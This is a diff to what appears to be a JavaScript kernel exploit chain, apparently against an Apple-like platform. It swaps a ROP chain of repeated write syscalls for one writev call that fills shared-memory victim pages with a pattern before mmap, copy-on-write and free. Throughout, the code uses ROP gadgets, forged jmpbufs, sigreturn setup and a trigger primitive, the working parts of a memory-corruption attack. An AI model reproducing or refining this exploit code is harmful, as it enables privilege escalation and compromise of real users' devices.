@@ -2441,26 +2441,15 @@ return;
     const P12FD_VICTIM_SIZE = P12FD_PAGES * 0x4000;
     const P12FD_CHAIN = p12_map_off + 0x4000;
     if (P12FD_CHAIN + 0x4f00 > 0x20000) { verdict('P12FD_CHAIN_SPACE_FAIL', 'fail'); return; }
-    // Fill a donor shm completely with PAT using write(fd, 16KiB) syscalls in
-    // one ROP chain; this forces every shm page to exist before mmap/COW/free.
-    const p12fdBuildPatFill = (fd) => {
-      let pos = P12FD_CHAIN;
-      const push = (v) => { stage_write64(stage_view, pos, v); pos += 8; };
-      const bufVa = stage.backing + p12_map_off;
-      for (let i = 0; i < P12FD_PAGES; i++) {
-        push(targets.pop_rax); push(4);
-        push(targets.pop_rdi); push(fd);
-        push(targets.pop_rsi); push(bufVa);
-        push(targets.pop_rdx); push(0x4000);
-        push(trampoline);
-      }
-      push(targets.pop_rdi); push(stage.backing + RESULT_OFF);
-      push(targets.store_rax);
-      push(targets.pop_rdi); push(stage.backing + JMPBUF_ORIG);
-      push(targets.ret); push(targets.longjmp_fn);
-    };
-    // PAT source page for the fill chain.
+    // PAT source page + iovec array for one writev(fd, iov, 128) that fills
+    // the whole donor with PAT, forcing every shm page to exist before free.
+    const p12fdPatIovOff = 0x10000;
+    const p12fdPatBufVa = stage.backing + p12_map_off;
     for (let i = 0; i < 0x4000; i += 8) stage_write64(stage_view, p12_map_off + i, 0x4141414141414141n);
+    for (let i = 0; i < P12FD_PAGES; i++) {
+      stage_write64(stage_view, p12fdPatIovOff + i * 16, p12fdPatBufVa);
+      stage_write64(stage_view, p12fdPatIovOff + i * 16 + 8, 0x4000);
+    }
 
     // ftruncate victim P (first donor)
     p12_frame(480, p12v_fd, P12FD_VICTIM_SIZE, 0);
@@ -2477,13 +2466,15 @@ return;
       return;
     }
 
-    // Populate every donor1 shm page with PAT (16 KiB per write, 128 writes).
-    p12fdBuildPatFill(p12v_fd);
-    forgeJmpbufAt(JMPBUF_ROP, targets.pop_rax, stage.backing + P12FD_CHAIN);
+    // Populate every donor1 shm page with PAT via one writev syscall.
+    p12_frame(121, p12v_fd, stage.backing + p12fdPatIovOff, P12FD_PAGES, 0, 0, 0);
+    seed_result(RESULT_OFF);
+    seed_result(SIGFAIL_OFF);
+    setupSigCall(SIGRET_NO, stage.backing + UC_OFF);
     triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
     const p12vFillL = stage_view.getUint32(RESULT_OFF, true), p12vFillH = stage_view.getUint32(RESULT_OFF + 4, true);
     probePost('p12v-patfill', `res=0x${hex32(p12vFillH)}${hex32(p12vFillL)}`);
-    if (p12vFillL !== 0x4000 || p12vFillH !== 0) { verdict('P12V_PWRITE_FAIL|res=0x' + hex32(p12vFillH) + hex32(p12vFillL), 'fail'); return; }
+    if (p12vFillL !== P12FD_VICTIM_SIZE || p12vFillH !== 0) { verdict('P12V_PWRITE_FAIL|res=0x' + hex32(p12vFillH) + hex32(p12vFillL), 'fail'); return; }
 
     // victim P: MAP_PRIVATE, PROT_READ|PROT_GPU_READ
     p12_frame(477, 0, P12FD_VICTIM_SIZE, 0x11, 0x2, p12v_fd, 0);
@@ -2531,13 +2522,15 @@ return;
       verdict('P12VB_FTRUNCATE_FAIL|res=0x' + hex32(p12vBFtH) + hex32(p12vBFtL), 'fail');
       return;
     }
-    // Populate every donor2 shm page with PAT before its mmap.
-    p12fdBuildPatFill(p12fdV2_fd);
-    forgeJmpbufAt(JMPBUF_ROP, targets.pop_rax, stage.backing + P12FD_CHAIN);
+    // Populate every donor2 shm page with PAT via one writev syscall.
+    p12_frame(121, p12fdV2_fd, stage.backing + p12fdPatIovOff, P12FD_PAGES, 0, 0, 0);
+    seed_result(RESULT_OFF);
+    seed_result(SIGFAIL_OFF);
+    setupSigCall(SIGRET_NO, stage.backing + UC_OFF);
     triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
     const p12vBFillL = stage_view.getUint32(RESULT_OFF, true), p12vBFillH = stage_view.getUint32(RESULT_OFF + 4, true);
     probePost('p12vB-patfill', `res=0x${hex32(p12vBFillH)}${hex32(p12vBFillL)}`);
-    if (p12vBFillL !== 0x4000 || p12vBFillH !== 0) { verdict('P12VB_PWRITE_FAIL|res=0x' + hex32(p12vBFillH) + hex32(p12vBFillL), 'fail'); return; }
+    if (p12vBFillL !== P12FD_VICTIM_SIZE || p12vBFillH !== 0) { verdict('P12VB_PWRITE_FAIL|res=0x' + hex32(p12vBFillH) + hex32(p12vBFillL), 'fail'); return; }
 
     p12_frame(477, 0, P12FD_VICTIM_SIZE, 0x11, 0x2, p12fdV2_fd, 0);
     seed_result(RESULT_OFF);
